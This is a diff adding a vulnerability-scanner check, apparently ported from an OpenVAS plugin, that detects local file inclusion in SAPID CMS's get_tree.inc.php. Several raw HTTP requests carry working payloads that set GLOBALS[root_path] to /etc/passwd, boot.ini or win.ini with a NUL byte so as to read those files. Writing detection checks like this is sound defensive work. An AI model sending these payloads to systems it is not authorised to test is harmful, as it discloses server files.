@@ -1,0 +1,111 @@
+# SAPID CMS — local file inclusion through the GLOBALS[root_path] parameter of usr/extensions/get_tree.inc.php
+#
+# usr/extensions/get_tree.inc.php of SAPID CMS uses the GLOBALS[root_path] request parameter as a path prefix without restricting it, so an absolute path and a trailing NUL byte include any file the web server can read.
+#
+# Detection (QoD 75, read-only): under /sapid, /cms and the web root, GET /usr/extensions/get_tree.inc.php?GLOBALS[root_path]=/etc/passwd%00
+# (and boot.ini, windows/win.ini); the reply must hold the content of one of them (root:...:0:0:, "[boot loader]" or
+# "for 16-bit app support"). The same request for a random non-existent file must not show any of them, so a
+# server that returns the same page whatever the parameter is is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_sapid_cms_51323.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file rules out catch-all servers.
+uid: 9359bb68-d160-4d6d-8cf2-cb9c70de3cf7
+name: "SAPID CMS get_tree.inc.php GLOBALS[root_path] local file inclusion"
+description: |
+  The get_tree.inc.php extension of SAPID CMS uses its GLOBALS[root_path] parameter as a path prefix without
+  restricting it, which allows local file inclusion and discloses files readable by the web server.
+
+  This check requests the script with GLOBALS[root_path] set to /etc/passwd, boot.ini or windows/win.ini (terminated
+  by a NUL byte) under /sapid, /cms and the web root, and reports the issue when the reply holds the content of one
+  of them, while a request for a random non-existent file does not. Nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [sapid, cms, lfi, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2012/gb_sapid_cms_51323.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/sapid", "/cms", ""]
+
+  - id: init-boot
+    action: set_var
+    var_name: boot
+    var_value: {connected: false, banner: ""}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/usr/extensions/get_tree.inc.php?GLOBALS[root_path]=/etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-boot
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/usr/extensions/get_tree.inc.php?GLOBALS[root_path]=/boot.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: boot
+
+  - id: read-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/usr/extensions/get_tree.inc.php?GLOBALS[root_path]=/windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: win
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/usr/extensions/get_tree.inc.php?GLOBALS[root_path]=/etc/{{sc.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b) || ereg("\\[boot loader\\]", b) || ereg("for 16-bit app support", b);
+      let any = hit.call(txt.call(pw)) || hit.call(txt.call(boot)) || hit.call(txt.call(win));
+      #{ ok: any && ctl.connected && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "SAPID CMS get_tree.inc.php GLOBALS[root_path] local file inclusion"
+        description: "A request to get_tree.inc.php with the GLOBALS[root_path] parameter set to a system file path returned the content of the file, while a request for a random non-existent file did not: any file readable by the web server can be disclosed."
+        remediation: "Update SAPID CMS to a release that validates the GLOBALS[root_path] parameter, or do not expose it to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/usr/extensions/get_tree.inc.php?GLOBALS[root_path]=/etc/passwd%00 (or boot.ini, windows/win.ini) returned system file content; a random non-existent file did not"
+      stop: true
